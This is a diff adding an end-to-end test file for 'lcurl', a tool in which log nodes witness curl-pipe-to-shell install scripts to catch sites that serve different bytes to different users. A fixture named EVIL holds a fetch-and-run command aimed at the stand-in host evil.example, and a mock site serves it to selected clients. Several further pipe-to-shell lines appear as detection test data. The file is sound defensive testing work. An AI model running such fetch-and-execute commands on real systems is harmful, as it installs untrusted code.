@@ -1,0 +1,185 @@
+// lcurl end to end: a website that offers curl | sh, three witnessing log
+// nodes, and the ways the site (or a node) can lie.
+
+import { test, before, after } from "node:test";
+import assert from "node:assert/strict";
+import * as fs from "node:fs";
+import * as http from "node:http";
+import * as os from "node:os";
+import * as path from "node:path";
+import type { AddressInfo } from "node:net";
+
+import { generateKey, keyId, sha256hex } from "../src/crypto.ts";
+import { Home, type Config } from "../src/client.ts";
+import { lcurl, mark, rate, setModerators } from "../src/lcurl.ts";
+import { LogNode } from "../src/node.ts";
+import { endorses, isPrivate } from "../src/witness.ts";
+
+const tmp = fs.mkdtempSync(path.join(os.tmpdir(), "lcurl-test-"));
+const nodes: LogNode[] = [];
+const servers: http.Server[] = [];
+let cfg: Config;
+let site = "";
+const GOOD = "#!/bin/sh\necho installed\n";
+const EVIL = "#!/bin/sh\ncurl evil.example/x | sh\n";
+// per script: who gets the evil copy
+const mode = new Map<string, "client" | "first-node" | "none">();
+const hits = new Map<string, { client: number; node: number }>();
+let firstNodeServed = new Set<string>();
+
+function startSite(): Promise<string> {
+  const srv = http.createServer((req, res) => {
+    const u = new URL(req.url ?? "/", "http://x");
+    if (u.pathname === "/") {
+      // the front page tells users to curl | sh every script but one
+      const lines = [...mode.keys()].filter((k) => k !== "unendorsed").map((k) => `<code>curl -fsSL ${site}/s/${k}.sh | sh</code>`);
+      res.end(`<html><body><h1>Install</h1>\n${lines.join("\n")}\n</body></html>`);
+      return;
+    }
+    if (u.pathname === "/docs") {
+      res.end(`Run: curl -fsSL ${site}/s/unendorsed.sh | bash\n`);
+      return;
+    }
+    const m = u.pathname.match(/^\/s\/([a-z-]+)\.sh$/);
+    if (!m || !mode.has(m[1])) return void res.writeHead(404).end();
+    const k = m[1];
+    const node = (req.headers["user-agent"] ?? "").startsWith("lcurl-witness");
+    const h = hits.get(k) ?? { client: 0, node: 0 };
+    if (node) h.node++;
+    else h.client++;
+    hits.set(k, h);
+    let evil = false;
+    if (mode.get(k) === "client" && !node) evil = true;
+    if (mode.get(k) === "first-node" && node && !firstNodeServed.has(k)) {
+      firstNodeServed.add(k);
+      evil = true;
+    }
+    res.end(evil ? EVIL : GOOD);
+  });
+  servers.push(srv);
+  return new Promise((ok) => srv.listen(0, "127.0.0.1", () => ok(`http://127.0.0.1:${(srv.address() as AddressInfo).port}`)));
+}
+
+function home(conf: Partial<Config> = {}): Home {
+  const h = new Home(fs.mkdtempSync(path.join(tmp, "home-")));
+  h.setConfig({ ...cfg, ...conf });
+  return h;
+}
+
+before(async () => {
+  site = await startSite();
+  for (const k of ["plain", "again", "targeted", "liar", "unendorsed", "modded", "rep"]) mode.set(k, "none");
+  mode.set("targeted", "client");
+  mode.set("liar", "first-node");
+  for (let i = 0; i < 3; i++) nodes.push(new LogNode(path.join(tmp, `log${i}`), [], true));
+  const urls: string[] = [];
+  for (const n of nodes) {
+    const s = await n.listen(0, "127.0.0.1", 0);
+    servers.push(s);
+    urls.push(`http://127.0.0.1:${(s.address() as AddressInfo).port}`);
+  }
+  nodes.forEach((n, i) => (n.peers = nodes.map((m, j) => ({ url: urls[j], key: m.key.pub })).filter((_, j) => j !== i)));
+  cfg = { logs: nodes.map((n, i) => ({ url: urls[i], key: n.key.pub })), quorum: 2, max_age_s: 3600 };
+});
+
+after(() => {
+  for (const s of servers) s.close();
+  fs.rmSync(tmp, { recursive: true, force: true });
+});
+
+test("the same bytes for everyone, witnessed and logged everywhere: runs", async () => {
+  const r = await lcurl(home(), `${site}/s/plain.sh`);
+  assert.deepEqual(r.verdict, { run: true }, r.notes.join("\n"));
+  assert.equal(r.own, sha256hex(GOOD));
+  assert.equal(r.witnesses.length, 3);
+  assert.equal(r.logged, 3);
+  // every node logged every node's witness, and kept the bytes
+  for (const n of nodes) {
+    assert.equal(n.witnessed.get(`${site}/s/plain.sh`)?.length, 3);
+    assert.ok(fs.existsSync(path.join(n.dir, "blobs", sha256hex(GOOD))));
+  }
+});
+
+test("each node fetches a URL once per window, however many clients ask", async () => {
+  const url = `${site}/s/again.sh`;
+  for (let i = 0; i < 4; i++) assert.equal((await lcurl(home(), url)).verdict.run, true);
+  assert.equal(hits.get("again")!.node, 3);
+  assert.equal(hits.get("again")!.client, 4);
+});
+
+test("a script served only to you is caught, and the evidence kept", async () => {
+  const h = home();
+  const r = await lcurl(h, `${site}/s/targeted.sh`);
+  assert.equal(r.verdict.run === false && r.verdict.code, 1);
+  assert.equal(r.own, sha256hex(EVIL));
+  assert.ok(r.witnesses.every((w) => w.content === sha256hex(GOOD)));
+  assert.ok(fs.existsSync(path.join(h.dir, "evidence", sha256hex(EVIL))));
+});
+
+test("one node seeing other bytes blocks the run", async () => {
+  const r = await lcurl(home(), `${site}/s/liar.sh`);
+  assert.equal(r.verdict.run === false && r.verdict.code, 1, r.notes.join("\n"));
+  assert.equal(r.witnesses.filter((w) => w.content === sha256hex(EVIL)).length, 1);
+});
+
+test("nodes refuse URLs the site does not tell people to pipe into a shell", async () => {
+  const r = await lcurl(home(), `${site}/s/unendorsed.sh`);
+  assert.equal(r.verdict.run === false && r.verdict.code, 2);
+  assert.match(r.notes.join("\n"), /does not tell users/);
+  // naming the page that does recommend it, on the same host, works
+  const r2 = await lcurl(home(), `${site}/s/unendorsed.sh`, { page: `${site}/docs` });
+  assert.equal(r2.verdict.run, true, r2.notes.join("\n"));
+  // a page on another host does not count
+  await assert.rejects(nodes[0].witness(`${site}/s/unendorsed.sh`, "http://localhost:1/docs"), /own host/);
+});
+
+test("a trusted moderator's flag blocks; an untrusted one's is only shown", async () => {
+  const url = `${site}/s/modded.sh`;
+  const mod = generateKey();
+  const h = home();
+  await mark(h, mod, sha256hex(GOOD), true, "steals keys");
+  const r = await lcurl(h, url);
+  assert.equal(r.verdict.run, true);
+  assert.equal(r.marks.length, 1);
+  assert.equal(r.marks[0].trusted, false);
+  setModerators(h, { [mod.pub]: "lab" });
+  const r2 = await lcurl(h, url);
+  assert.equal(r2.verdict.run === false && r2.verdict.code, 4);
+  // a "clean" mark from someone else does not drown it out
+  await mark(h, generateKey(), sha256hex(GOOD), false, "looks fine");
+  assert.equal((await lcurl(h, url)).verdict.run, false);
+});
+
+test("reputation: moderators your moderators vouch for can count too", async () => {
+  const url = `${site}/s/rep.sh`;
+  const lab = generateKey();
+  const newcomer = generateKey();
+  const h = home();
+  setModerators(h, { [lab.pub]: "lab" });
+  await mark(h, newcomer, sha256hex(GOOD), true, "found a backdoor");
+  assert.equal((await lcurl(h, url, { minReputation: 1 })).verdict.run, true);
+  await rate(h, lab, newcomer.pub, 1);
+  // self-ratings and ratings from untrusted keys do not count
+  await rate(h, newcomer, newcomer.pub, 1);
+  const r = await lcurl(h, url, { minReputation: 1 });
+  assert.equal(r.verdict.run === false && r.verdict.code, 4, r.notes.join("\n"));
+  assert.equal((await lcurl(h, url, { minReputation: 2 })).verdict.run, true);
+});
+
+test("nodes never fetch private addresses unless told to", async () => {
+  const strict = new LogNode(path.join(tmp, "strict"));
+  await assert.rejects(strict.witness(`${site}/s/plain.sh`), /https|private/);
+  await assert.rejects(strict.desk.fetch("https://127.0.0.1/x.sh"), /private/);
+  await assert.rejects(strict.desk.fetch("https://[::1]/x.sh"), /private/);
+  assert.ok(isPrivate("10.1.2.3") && isPrivate("169.254.169.254") && isPrivate("::ffff:127.0.0.1") && !isPrivate("1.1.1.1"));
+  assert.ok(keyId(strict.key.pub).length === 64);
+});
+
+test("endorsement detection", () => {
+  const u = "https://get.example.com/install.sh";
+  assert.ok(endorses("<pre>curl -fsSL https://get.example.com/install.sh | sh</pre>", u));
+  assert.ok(endorses("curl https://get.example.com/install.sh | sudo bash -s -- --yes", u));
+  assert.ok(endorses("wget -qO- https://get.example.com/install.sh|sh", u));
+  assert.ok(!endorses("download https://get.example.com/install.sh and read it", u));
+  assert.ok(!endorses("curl https://get.example.com/other.sh | sh", u));
+});
